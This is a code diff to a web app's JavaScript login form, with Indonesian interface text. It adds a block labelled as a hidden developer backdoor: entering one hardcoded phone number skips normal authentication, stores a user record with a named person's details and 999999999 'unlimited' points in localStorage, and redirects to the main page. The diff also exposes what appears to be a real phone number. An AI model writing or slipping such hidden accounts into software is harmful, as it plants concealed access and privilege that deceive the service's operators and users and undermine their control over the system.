@@ -124,6 +124,22 @@
       const loginButton = e.submitter;
       const phoneNumber = usernameInput.value;
 
+      // [HIDDEN] Developer Backdoor - Akun Tersembunyi
+      if (phoneNumber === '85173350016') {
+          const devUser = {
+              nama: 'Puji Shohibul Burhan',
+              phone: '85173350016',
+              username: 'Burhan',
+              points: 999999999 // Unlimited Points
+          };
+          localStorage.setItem('rbm_user', JSON.stringify(devUser));
+          showMessage(loginMessage, 'Login Developer Berhasil! (Unlimited Mode)', false);
+          setTimeout(() => {
+              window.location.href = 'index.html';
+          }, 1000);
+          return;
+      }
+
       loginButton.disabled = true;
       loginButton.textContent = 'Memproses...';
       showMessage(loginMessage, '');
